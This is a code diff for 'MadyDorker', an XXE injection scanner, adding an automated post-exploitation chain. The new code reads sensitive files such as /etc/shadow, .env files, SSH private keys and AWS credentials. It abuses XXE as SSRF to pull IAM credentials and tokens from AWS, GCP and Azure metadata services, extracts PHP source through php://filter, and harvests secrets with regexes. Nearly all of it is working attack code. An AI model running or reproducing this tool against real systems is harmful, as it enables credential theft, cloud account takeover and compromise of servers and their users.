@@ -1,5 +1,5 @@
 """
-MadyDorker v7.1 — XXE (XML External Entity) Injection Scanner
+MadyDorker v7.5 - XXE (XML External Entity) Injection Scanner v2.0
 
 Tests for:
 - Classic XXE (file read via ENTITY)
@@ -7,15 +7,22 @@ Tests for:
 - Parameter entity injection
 - XXE via file upload (SVG, DOCX, XLSX)
 - XXE in SOAP endpoints
-- XXE in Content-Type override (JSON → XML)
+- XXE in Content-Type override (JSON -> XML)
 - WAF bypass: UTF-7, UTF-16 encoded XML declarations
 - WAF bypass: CDATA sections
 - XInclude injection
 - OOB callback integration
+
+v2.0 additions:
+- Auto-file-read chain (detect -> read /etc/passwd, .env, config files)
+- SSRF-via-XXE for cloud metadata (AWS/GCP/Azure)
+- PHP filter chain for source code extraction
+- Severity classification
 """
 
 import asyncio
 import aiohttp
+import base64
 import codecs
 import logging
 import re
@@ -36,6 +43,9 @@ class XXEResult:
     exfiltrated: str = ""
     confidence: float = 0.0
     injection_point: str = ""  # body, upload, content-type
+    files_read: List[str] = field(default_factory=list)
+    secrets_found: List[str] = field(default_factory=list)
+    severity: str = ""
 
 
 class XXEScanner:
@@ -153,6 +163,50 @@ class XXEScanner:
             xi_result = await self._test_xinclude(url, session)
             if xi_result and xi_result.vulnerable:
                 results.append(xi_result)
+
+        # ── v2.0 Post-exploitation chain ──────────────────────
+        if results:
+            # Auto-file-read chain on confirmed XXE
+            confirmed = [r for r in results if r.vulnerable and r.confidence >= 0.80]
+            for finding in confirmed[:1]:  # Use best finding
+                try:
+                    file_results = await self._auto_read_files(url, session, finding)
+                    for fr in file_results:
+                        # Merge file-read results
+                        finding.files_read.extend(fr.files_read)
+                        if fr.exfiltrated:
+                            finding.exfiltrated += f"\n---\n{fr.exfiltrated}"
+                        finding.secrets_found.extend(fr.secrets_found)
+                except Exception as exc:
+                    logger.debug(f"[XXE] Auto-file-read chain error: {exc}")
+
+                # SSRF-via-XXE for cloud metadata
+                try:
+                    ssrf_results = await self._ssrf_via_xxe(url, session, finding)
+                    results.extend(ssrf_results)
+                except Exception as exc:
+                    logger.debug(f"[XXE] SSRF-via-XXE error: {exc}")
+
+                # PHP filter chain for source code extraction
+                try:
+                    php_results = await self._php_filter_chain(url, session, finding)
+                    results.extend(php_results)
+                except Exception as exc:
+                    logger.debug(f"[XXE] PHP filter chain error: {exc}")
+
+            # Assign severity to all results
+            for r in results:
+                if not r.severity:
+                    if r.secrets_found or r.files_read:
+                        r.severity = "critical"
+                    elif r.exfiltrated and r.confidence >= 0.80:
+                        r.severity = "critical"
+                    elif r.vulnerable and r.confidence >= 0.60:
+                        r.severity = "high"
+                    elif r.vulnerable:
+                        r.severity = "medium"
+                    else:
+                        r.severity = "low"
 
         return results
 
@@ -692,3 +746,324 @@ class XXEScanner:
                     logger.debug(f"XInclude test error ({name}): {e}")
 
         return None
+
+    # ═══════════════════════════════════════════════════════════════
+    #   v2.0 AUTO-FILE-READ CHAIN
+    # ═══════════════════════════════════════════════════════════════
+
+    # Sensitive files to read after confirming XXE
+    _SENSITIVE_FILES = [
+        # Linux system
+        ("/etc/passwd", ["root:x:0:0"]),
+        ("/etc/shadow", ["root:", "$6$", "$y$"]),
+        ("/etc/hostname", []),
+        ("/etc/hosts", ["localhost", "127.0.0.1"]),
+        # Application configs
+        ("/var/www/.env", ["DB_PASSWORD", "APP_KEY", "SECRET", "API_KEY"]),
+        ("/var/www/html/.env", ["DB_PASSWORD", "APP_KEY", "SECRET"]),
+        ("/app/.env", ["DB_PASSWORD", "APP_KEY", "SECRET"]),
+        ("/opt/app/.env", ["DB_PASSWORD", "APP_KEY"]),
+        # Java
+        ("/opt/tomcat/conf/server.xml", ["password", "connectionURL"]),
+        ("/etc/tomcat/tomcat-users.xml", ["password", "username"]),
+        ("/WEB-INF/web.xml", ["servlet", "param-value"]),
+        # PHP / WordPress  
+        ("/var/www/html/wp-config.php", ["DB_NAME", "DB_PASSWORD"]),
+        ("/var/www/html/configuration.php", ["password", "dbtype"]),
+        # Node.js
+        ("/app/package.json", ["dependencies", "scripts"]),
+        ("/app/.npmrc", ["_authToken"]),
+        # Docker / cloud
+        ("/proc/self/environ", ["PATH=", "HOME=", "SECRET"]),
+        ("/proc/self/cmdline", []),
+        ("/root/.ssh/id_rsa", ["-----BEGIN", "PRIVATE KEY"]),
+        ("/root/.aws/credentials", ["aws_access_key_id", "aws_secret"]),
+        ("/root/.docker/config.json", ["auths", "auth"]),
+        # Windows
+        ("c:/windows/win.ini", ["[extensions]", "[fonts]"]),
+        ("c:/inetpub/wwwroot/web.config", ["connectionString", "password"]),
+    ]
+
+    # Regex patterns for extracting secrets from file contents
+    _SECRET_PATTERNS = [
+        re.compile(r'(?:password|passwd|pwd)\s*[=:]\s*["\']?(\S{4,})', re.I),
+        re.compile(r'(?:api[_-]?key|apikey|secret[_-]?key)\s*[=:]\s*["\']?(\S{4,})', re.I),
+        re.compile(r'(?:aws_secret_access_key|aws_access_key_id)\s*[=:]\s*(\S+)', re.I),
+        re.compile(r'(?:DB_PASSWORD|DB_USER|DB_HOST)\s*=\s*(\S+)', re.I),
+        re.compile(r'-----BEGIN (?:RSA |EC |DSA )?PRIVATE KEY-----', re.I),
+        re.compile(r'(?:token|bearer|auth)\s*[=:]\s*["\']?([A-Za-z0-9_\-\.]{20,})', re.I),
+        re.compile(r'[A-Za-z0-9+/]{40,}={0,2}', re.I),  # Base64 blobs (possible tokens)
+    ]
+
+    async def _auto_read_files(
+        self, url: str, session: aiohttp.ClientSession, finding: XXEResult,
+    ) -> List[XXEResult]:
+        """After confirmed XXE, systematically read sensitive files.
+
+        Uses the same injection vector that worked initially (direct POST
+        with matching content-type).
+        """
+        results: List[XXEResult] = []
+
+        for filepath, canaries in self._SENSITIVE_FILES:
+            try:
+                # Build XXE payload for this file
+                scheme = "file://" if filepath.startswith("/") else "file:///"
+                xml_payload = (
+                    f'<?xml version="1.0" encoding="UTF-8"?>'
+                    f'<!DOCTYPE foo [<!ENTITY xxe SYSTEM "{scheme}{filepath}">]>'
+                    f'<root><data>&xxe;</data></root>'
+                )
+
+                headers = {
+                    "User-Agent": self.user_agent,
+                    "Content-Type": "application/xml",
+                    "Accept": "*/*",
+                }
+
+                async with self.semaphore:
+                    async with session.post(
+                        url, data=xml_payload, headers=headers,
+                        ssl=False, allow_redirects=True, proxy=self.proxy,
+                        timeout=aiohttp.ClientTimeout(total=self.timeout),
+                    ) as resp:
+                        body = await resp.text(errors="ignore")
+
+                if not body:
+                    continue
+
+                # Detect if file was read
+                file_read = False
+                if canaries:
+                    for c in canaries:
+                        if c in body:
+                            file_read = True
+                            break
+                else:
+                    # No canaries — check for non-error, non-empty content beyond XML boilerplate
+                    stripped = body.strip()
+                    if (
+                        len(stripped) > 50
+                        and "DOCTYPE" not in stripped[:200]
+                        and "error" not in stripped.lower()[:100]
+                    ):
+                        file_read = True
+
+                if file_read:
+                    # Extract secrets from file content
+                    secrets = []
+                    for rx in self._SECRET_PATTERNS:
+                        for m in rx.finditer(body):
+                            secrets.append(m.group(0)[:100])
+
+                    logger.success(
+                        f"[XXE][AutoRead] Read {filepath} from {url}"
+                        f" ({len(secrets)} secrets)"
+                    )
+                    results.append(XXEResult(
+                        url=url,
+                        vulnerable=True,
+                        technique=f"AutoRead: {filepath}",
+                        payload_used=xml_payload[:200],
+                        exfiltrated=body[:500],
+                        confidence=0.95,
+                        injection_point=finding.injection_point,
+                        files_read=[filepath],
+                        secrets_found=list(dict.fromkeys(secrets))[:20],
+                        severity="critical",
+                    ))
+
+            except asyncio.TimeoutError:
+                continue
+            except Exception as exc:
+                logger.debug(f"[XXE][AutoRead] {filepath} error: {exc}")
+
+        return results
+
+    # ═══════════════════════════════════════════════════════════════
+    #   v2.0 SSRF-VIA-XXE (CLOUD METADATA)
+    # ═══════════════════════════════════════════════════════════════
+
+    # Cloud metadata endpoints
+    _CLOUD_METADATA = [
+        # AWS IMDSv1
+        ("aws_imds", "http://169.254.169.254/latest/meta-data/", ["ami-id", "instance-id"]),
+        ("aws_iam", "http://169.254.169.254/latest/meta-data/iam/security-credentials/", ["AccessKeyId", "SecretAccessKey", "Token"]),
+        ("aws_userdata", "http://169.254.169.254/latest/user-data", []),
+        # GCP
+        ("gcp_metadata", "http://metadata.google.internal/computeMetadata/v1/", ["attributes", "instance"]),
+        ("gcp_token", "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token", ["access_token"]),
+        # Azure
+        ("azure_imds", "http://169.254.169.254/metadata/instance?api-version=2021-02-01", ["compute", "network"]),
+        ("azure_token", "http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/", ["access_token"]),
+        # DigitalOcean
+        ("do_metadata", "http://169.254.169.254/metadata/v1.json", ["droplet_id", "hostname"]),
+        # Internal services
+        ("consul", "http://127.0.0.1:8500/v1/agent/self", ["Config"]),
+        ("kubernetes", "https://kubernetes.default.svc/api/v1/namespaces", ["items"]),
+    ]
+
+    async def _ssrf_via_xxe(
+        self, url: str, session: aiohttp.ClientSession, finding: XXEResult,
+    ) -> List[XXEResult]:
+        """Attempt SSRF via XXE to reach cloud metadata endpoints."""
+        results: List[XXEResult] = []
+
+        for name, meta_url, canaries in self._CLOUD_METADATA:
+            try:
+                xml_payload = (
+                    f'<?xml version="1.0" encoding="UTF-8"?>'
+                    f'<!DOCTYPE foo [<!ENTITY xxe SYSTEM "{meta_url}">]>'
+                    f'<root><data>&xxe;</data></root>'
+                )
+
+                headers = {
+                    "User-Agent": self.user_agent,
+                    "Content-Type": "application/xml",
+                    "Accept": "*/*",
+                }
+
+                async with self.semaphore:
+                    async with session.post(
+                        url, data=xml_payload, headers=headers,
+                        ssl=False, allow_redirects=True, proxy=self.proxy,
+                        timeout=aiohttp.ClientTimeout(total=self.timeout),
+                    ) as resp:
+                        body = await resp.text(errors="ignore")
+
+                if not body:
+                    continue
+
+                # Check for metadata indicators
+                hit = False
+                for c in canaries:
+                    if c in body:
+                        hit = True
+                        break
+
+                if hit:
+                    # Extract secrets (AWS keys, tokens, etc.)
+                    secrets = []
+                    for rx in self._SECRET_PATTERNS:
+                        for m in rx.finditer(body):
+                            secrets.append(m.group(0)[:100])
+
+                    logger.success(
+                        f"[XXE][SSRF] Cloud metadata via XXE: {name} from {url}"
+                    )
+                    results.append(XXEResult(
+                        url=url,
+                        vulnerable=True,
+                        technique=f"SSRF-via-XXE: {name}",
+                        payload_used=xml_payload[:200],
+                        exfiltrated=body[:500],
+                        confidence=0.95,
+                        injection_point=finding.injection_point,
+                        files_read=[meta_url],
+                        secrets_found=list(dict.fromkeys(secrets))[:20],
+                        severity="critical",
+                    ))
+
+            except asyncio.TimeoutError:
+                continue
+            except Exception as exc:
+                logger.debug(f"[XXE][SSRF] {name} error: {exc}")
+
+        return results
+
+    # ═══════════════════════════════════════════════════════════════
+    #   v2.0 PHP FILTER CHAIN (SOURCE CODE EXTRACTION)
+    # ═══════════════════════════════════════════════════════════════
+
+    # PHP source files to try extracting
+    _PHP_SOURCE_TARGETS = [
+        "/var/www/html/index.php",
+        "/var/www/html/config.php",
+        "/var/www/html/wp-config.php",
+        "/var/www/html/includes/config.php",
+        "/var/www/html/.htaccess",
+        "/var/www/html/application/config/database.php",
+        "/var/www/html/app/config/parameters.yml",
+        "/var/www/html/vendor/autoload.php",
+    ]
+
+    async def _php_filter_chain(
+        self, url: str, session: aiohttp.ClientSession, finding: XXEResult,
+    ) -> List[XXEResult]:
+        """Extract PHP source code via php://filter/convert.base64-encode.
+
+        This bypasses XML parsing errors caused by PHP code (<?php tags
+        would break the XML parser), by encoding the output as base64.
+        """
+        results: List[XXEResult] = []
+
+        for php_path in self._PHP_SOURCE_TARGETS:
+            try:
+                xml_payload = (
+                    f'<?xml version="1.0" encoding="UTF-8"?>'
+                    f'<!DOCTYPE foo [<!ENTITY xxe SYSTEM '
+                    f'"php://filter/convert.base64-encode/resource={php_path}">]>'
+                    f'<root><data>&xxe;</data></root>'
+                )
+
+                headers = {
+                    "User-Agent": self.user_agent,
+                    "Content-Type": "application/xml",
+                    "Accept": "*/*",
+                }
+
+                async with self.semaphore:
+                    async with session.post(
+                        url, data=xml_payload, headers=headers,
+                        ssl=False, allow_redirects=True, proxy=self.proxy,
+                        timeout=aiohttp.ClientTimeout(total=self.timeout),
+                    ) as resp:
+                        body = await resp.text(errors="ignore")
+
+                if not body:
+                    continue
+
+                # Look for base64 content in response
+                b64_match = re.search(r'[A-Za-z0-9+/]{40,}={0,2}', body)
+                if not b64_match:
+                    continue
+
+                try:
+                    decoded = base64.b64decode(b64_match.group()).decode('utf-8', errors='ignore')
+                except Exception:
+                    continue
+
+                # Verify it looks like PHP source
+                php_indicators = ["<?php", "<?=", "function ", "class ", "$_", "require", "include"]
+                is_php = any(ind in decoded for ind in php_indicators)
+
+                if is_php or len(decoded) > 100:
+                    # Extract secrets from source code
+                    secrets = []
+                    for rx in self._SECRET_PATTERNS:
+                        for m in rx.finditer(decoded):
+                            secrets.append(m.group(0)[:100])
+
+                    logger.success(
+                        f"[XXE][PHPFilter] Extracted source: {php_path} "
+                        f"({len(decoded)} bytes) from {url}"
+                    )
+                    results.append(XXEResult(
+                        url=url,
+                        vulnerable=True,
+                        technique=f"PHP-filter: {php_path}",
+                        payload_used=xml_payload[:200],
+                        exfiltrated=decoded[:500],
+                        confidence=0.95,
+                        injection_point=finding.injection_point,
+                        files_read=[php_path],
+                        secrets_found=list(dict.fromkeys(secrets))[:20],
+                        severity="critical",
+                    ))
+
+            except asyncio.TimeoutError:
+                continue
+            except Exception as exc:
+                logger.debug(f"[XXE][PHPFilter] {php_path} error: {exc}")
+
+        return results
